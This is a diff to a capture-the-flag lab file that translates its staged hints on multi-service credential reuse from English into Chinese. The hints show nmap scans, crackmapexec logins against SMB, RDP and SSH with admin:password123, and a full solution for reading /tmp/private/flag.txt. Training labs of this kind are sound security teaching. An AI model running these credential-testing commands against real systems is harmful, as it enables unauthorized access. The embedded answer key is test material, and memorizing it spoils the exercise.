@@ -25,56 +25,52 @@ hints:
   - id: 1
     unlock_after_minutes: 0
     text: |
-      ## Understanding Multi-Service Credential Reuse
+      ## 理解多服务凭据复用
 
-      **Multi-service credential reuse** extends the concept of cross-service
-      credential reuse to cover **three or more** different services. In enterprise
-      environments, it is extremely common to find the same credentials working
-      across SMB, RDP, SSH, and other services simultaneously.
+      **多服务凭据复用**把跨服务凭据复用的概念扩展到**三个或更多**不同的服务。在企业环境中，同一组凭据同时适用于 SMB、RDP、SSH 及其他服务的情况极为常见。
 
-      ### The Three Services in This Lab
+      ### 本练习中的三个服务
 
-      | Service | Port | Protocol | Purpose |
+      | 服务 | 端口 | 协议 | 用途 |
       |---------|------|----------|---------|
-      | SMB | 445 | TCP | File sharing (Samba) |
-      | RDP | 3389 | TCP | Remote Desktop (xrdp) |
-      | SSH | 22 | TCP | Secure Shell (command line) |
+      | SMB | 445 | TCP | 文件共享（Samba） |
+      | RDP | 3389 | TCP | 远程桌面（xrdp） |
+      | SSH | 22 | TCP | 安全 Shell（命令行） |
 
-      ### Why Multi-Service Reuse is Dangerous
+      ### 为什么多服务复用很危险
 
-      Each service provides a different type of access:
-      - **SMB** gives access to file shares - useful for data exfiltration
-      - **RDP** gives a full graphical desktop - useful for interactive access
-      - **SSH** gives command-line access - useful for executing commands
+      每种服务提供不同类型的访问：
+      - **SMB** 提供文件共享访问——适合数据外传
+      - **RDP** 提供完整的图形桌面——适合交互式访问
+      - **SSH** 提供命令行访问——适合执行命令
 
-      When the same credentials work on all three, an attacker has:
-      - Multiple paths to access the system
-      - Redundant access if one service is blocked
-      - Different capabilities depending on the service used
+      当同一组凭据对三者都有效时，攻击者就拥有：
+      - 多条访问系统的路径
+      - 某个服务被阻断时的冗余访问
+      - 视所用服务而定的不同能力
 
-      ### Your Goal
+      ### 你的目标
 
-      1. Enumerate all three services on the target
-      2. Test credentials against each service
-      3. Demonstrate that the same credentials work on SMB, RDP, and SSH
-      4. Use one of these access methods to retrieve the flag
+      1. 枚举目标上的全部三个服务
+      2. 针对每个服务测试凭据
+      3. 证明同一组凭据在 SMB、RDP 和 SSH 上都有效
+      4. 使用其中一种访问方式获取 Flag
 
-      Think about which service gives you the most direct path to read
-      files on the target system.
+      想一想，哪种服务能给你最直接的路径来读取目标系统上的文件。
 
   - id: 2
     unlock_after_minutes: 5
     text: |
-      ## Tools for Multi-Service Credential Testing
+      ## 用于多服务凭据测试的工具
 
-      ### Install Required Tools
+      ### 安装所需工具
       ```bash
       sudo apt install smbclient crackmapexec freerdp2-x11 openssh-client
       ```
 
-      ### SMB Tools (Port 445)
+      ### SMB 工具（445 端口）
 
-      **smbclient:**
+      **smbclient：**
       ```bash
       # List shares
       smbclient -L //<target> -U <user>%<pass>
@@ -82,60 +78,58 @@ hints:
       smbclient //<target>/<share> -U <user>%<pass>
       ```
 
-      **crackmapexec:**
+      **crackmapexec：**
       ```bash
       crackmapexec smb <target> -u <user> -p <pass>
       ```
 
-      ### RDP Tools (Port 3389)
+      ### RDP 工具（3389 端口）
 
-      **xfreerdp:**
+      **xfreerdp：**
       ```bash
       xfreerdp /v:<target> /u:<user> /p:<pass> /cert:ignore
       ```
 
-      **crackmapexec:**
+      **crackmapexec：**
       ```bash
       crackmapexec rdp <target> -u <user> -p <pass>
       ```
 
-      ### SSH Tools (Port 22)
+      ### SSH 工具（22 端口）
 
-      **ssh:**
+      **ssh：**
       ```bash
       ssh <user>@<target>
       # Enter password when prompted
       ```
 
-      **crackmapexec:**
+      **crackmapexec：**
       ```bash
       crackmapexec ssh <target> -u <user> -p <pass>
       ```
 
-      ### CrackMapExec: Multi-Protocol Testing
+      ### CrackMapExec：多协议测试
 
-      CrackMapExec is particularly useful here because it supports
-      **multiple protocols** with the same syntax:
+      CrackMapExec 在这里特别好用，因为它用同一套语法支持**多种协议**：
       ```bash
       crackmapexec smb <target> -u <user> -p <pass>
       crackmapexec rdp <target> -u <user> -p <pass>
       crackmapexec ssh <target> -u <user> -p <pass>
       ```
 
-      This makes it easy to test the same credentials across all services
-      quickly and consistently.
+      这样你就能快速、一致地在所有服务上测试同一组凭据。
 
   - id: 3
     unlock_after_minutes: 10
     text: |
-      ## Practical Multi-Service Testing Examples
+      ## 多服务测试的实际示例
 
-      ### Step 1: Full Port Scan
+      ### 步骤 1：完整端口扫描
       ```bash
       nmap -sV -p 22,445,3389 <target>
       ```
 
-      Expected output:
+      预期输出：
       ```
       PORT     STATE SERVICE       VERSION
       22/tcp   open  ssh           OpenSSH 8.x
@@ -143,7 +137,7 @@ hints:
       3389/tcp open  ms-wbt-server xrdp
       ```
 
-      ### Step 2: Rapid Credential Testing with CrackMapExec
+      ### 步骤 2：用 CrackMapExec 快速测试凭据
       ```bash
       # Test all three protocols
       crackmapexec smb <target> -u admin -p password123
@@ -151,52 +145,51 @@ hints:
       crackmapexec ssh <target> -u admin -p password123
       ```
 
-      Expected output for each:
+      每个协议的预期输出：
       ```
       SMB  <target>  445   TARGET  [+] admin:password123
       RDP  <target>  3389  TARGET  [+] admin:password123
       SSH  <target>  22    TARGET  [+] admin:password123
       ```
 
-      All three showing `[+]` confirms credential reuse across all services.
+      三者都显示 `[+]`，就确认了凭据在所有服务上均可复用。
 
-      ### Step 3: Access via Each Service
+      ### 步骤 3：通过各服务访问
 
-      **SMB - Check file shares:**
+      **SMB - 检查文件共享：**
       ```bash
       smbclient -L //<target> -U admin%password123
       smbclient //<target>/private -U admin%password123 -c "ls"
       ```
 
-      **SSH - Direct command execution:**
+      **SSH - 直接执行命令：**
       ```bash
       ssh admin@<target>
       # Password: password123
       # Then: ls /tmp/
       ```
 
-      **RDP - Graphical desktop:**
+      **RDP - 图形桌面：**
       ```bash
       xfreerdp /v:<target> /u:admin /p:password123 /cert:ignore
       ```
 
-      ### Key Insight
+      ### 关键思路
 
-      SSH provides the most direct path to read files. You can execute
-      commands like `cat /tmp/private/flag.txt` immediately after connecting.
+      SSH 提供了读取文件最直接的路径。连接之后，你可以立即执行 `cat /tmp/private/flag.txt` 这样的命令。
 
   - id: 4
     unlock_after_minutes: 15
     text: |
-      ## Step-by-Step Multi-Service Reuse Workflow
+      ## 逐步执行多服务复用的工作流
 
-      ### Phase 1: Reconnaissance
+      ### 阶段 1：侦察
       ```bash
       # Comprehensive port scan
       nmap -sV -p 22,445,3389 <target>
       ```
 
-      ### Phase 2: Credential Testing Across All Services
+      ### 阶段 2：在所有服务上测试凭据
       ```bash
       # Test SMB
       crackmapexec smb <target> -u admin -p password123
@@ -208,10 +201,9 @@ hints:
       crackmapexec ssh <target> -u admin -p password123
       ```
 
-      Document which services accept the credentials. All three should
-      show `[+]` indicating successful authentication.
+      记录哪些服务接受这些凭据。三者都应显示 `[+]`，表示认证成功。
 
-      ### Phase 3: SMB Enumeration
+      ### 阶段 3：SMB 枚举
       ```bash
       # List available shares
       smbclient -L //<target> -U admin%password123
@@ -224,7 +216,7 @@ hints:
       smb: \> exit
       ```
 
-      ### Phase 4: SSH Access for Flag Retrieval
+      ### 阶段 4：通过 SSH 访问并获取 Flag
       ```bash
       # SSH gives direct command-line access
       ssh admin@<target>
@@ -235,62 +227,61 @@ hints:
       cat /tmp/private/flag.txt
       ```
 
-      ### Phase 5: Verify via RDP (Optional)
+      ### 阶段 5：通过 RDP 验证（可选）
       ```bash
       xfreerdp /v:<target> /u:admin /p:password123 /cert:ignore
       # Open terminal, run: cat /tmp/private/flag.txt
       ```
 
-      ### Key Point
+      ### 关键点
 
-      The flag is at `/tmp/private/flag.txt`. SSH is the fastest way to
-      retrieve it - one command after connecting.
+      Flag 位于 `/tmp/private/flag.txt`。SSH 是获取它最快的方式——连接后只需一条命令。
 
   - id: 5
     unlock_after_minutes: 20
     text: |
-      ## Exact Commands to Solve This Lab
+      ## 解决本练习的精确命令
 
-      ### 1. Scan the Target
+      ### 1. 扫描目标
       ```bash
       nmap -sV -p 22,445,3389 <target>
       ```
 
-      ### 2. Verify Credentials on All Three Services
+      ### 2. 在三个服务上验证凭据
       ```bash
       crackmapexec smb <target> -u admin -p password123
       crackmapexec rdp <target> -u admin -p password123
       crackmapexec ssh <target> -u admin -p password123
       ```
 
-      ### 3. Enumerate SMB Shares
+      ### 3. 枚举 SMB 共享
       ```bash
       smbclient -L //<target> -U admin%password123
       ```
 
-      ### 4. Connect via SSH and Read the Flag
+      ### 4. 通过 SSH 连接并读取 Flag
       ```bash
       ssh admin@<target>
       ```
-      When prompted for password, enter: `password123`
+      提示输入密码时，输入：`password123`
 
-      Once connected:
+      连接后：
       ```bash
       cat /tmp/private/flag.txt
       ```
 
-      ### Alternative: One-Shot SSH Command
+      ### 备选方案：单条 SSH 命令
       ```bash
       sshpass -p 'password123' ssh -o StrictHostKeyChecking=no admin@<target> "cat /tmp/private/flag.txt"
       ```
-      (Install sshpass: `sudo apt install sshpass`)
+      （安装 sshpass：`sudo apt install sshpass`）
 
-      ### Alternative: CrackMapExec with Command Execution
+      ### 备选方案：用 CrackMapExec 执行命令
       ```bash
       crackmapexec ssh <target> -u admin -p password123 -x "cat /tmp/private/flag.txt"
       ```
 
-      ### Alternative: Via SMB Share
+      ### 备选方案：通过 SMB 共享
       ```bash
       smbclient //<target>/private -U admin%password123 -c "ls"
       # If flag.txt is in the share:
@@ -300,9 +291,9 @@ hints:
   - id: 6
     unlock_after_minutes: 25
     text: |
-      ## Complete Solution Walkthrough
+      ## 完整的解题过程
 
-      ### Full Command Sequence
+      ### 完整命令序列
 
       ```bash
       # Step 1: Identify all services
@@ -333,29 +324,25 @@ hints:
       # Output: OCR{...}
       ```
 
-      ### Summary
+      ### 小结
 
-      | Step | Action | Tool | Service |
+      | 步骤 | 操作 | 工具 | 服务 |
       |------|--------|------|---------|
-      | 1 | Port scan | `nmap` | All |
-      | 2 | Test SMB | `crackmapexec smb` | SMB 445 |
-      | 3 | Test RDP | `crackmapexec rdp` | RDP 3389 |
-      | 4 | Test SSH | `crackmapexec ssh` | SSH 22 |
-      | 5 | Connect | `ssh` | SSH 22 |
-      | 6 | Read flag | `cat /tmp/private/flag.txt` | Filesystem |
+      | 1 | 端口扫描 | `nmap` | 全部 |
+      | 2 | 测试 SMB | `crackmapexec smb` | SMB 445 |
+      | 3 | 测试 RDP | `crackmapexec rdp` | RDP 3389 |
+      | 4 | 测试 SSH | `crackmapexec ssh` | SSH 22 |
+      | 5 | 连接 | `ssh` | SSH 22 |
+      | 6 | 读取 Flag | `cat /tmp/private/flag.txt` | 文件系统 |
 
-      ### Key Takeaways
+      ### 关键要点
 
-      - The credentials `admin:password123` worked on all three services:
-        SMB (445), RDP (3389), and SSH (22)
-      - This demonstrates **multi-service credential reuse** - a single
-        compromised credential provides access through multiple protocols
-      - SSH was the fastest path to retrieve the flag at `/tmp/private/flag.txt`
-      - In real-world assessments, always test credentials against every
-        discovered service to map the full scope of credential reuse
-      - Each service provides different capabilities: SMB for files,
-        RDP for desktop access, SSH for command execution
-      - Submit the flag value in the format `OCR{...}`
+      - 凭据 `admin:password123` 在三个服务上都有效：SMB（445）、RDP（3389）和 SSH（22）
+      - 这演示了**多服务凭据复用**——一组泄露的凭据就能通过多种协议提供访问
+      - SSH 是获取 `/tmp/private/flag.txt` 中最快的方式
+      - 在真实评估中，始终针对每一个发现的服务测试凭据，以摸清凭据复用的完整范围
+      - 每种服务提供不同的能力：SMB 用于文件，RDP 用于桌面访问，SSH 用于命令执行
+      - 按 `OCR{...}` 格式提交 Flag 值
 
 credentials:
   - username: "admin"
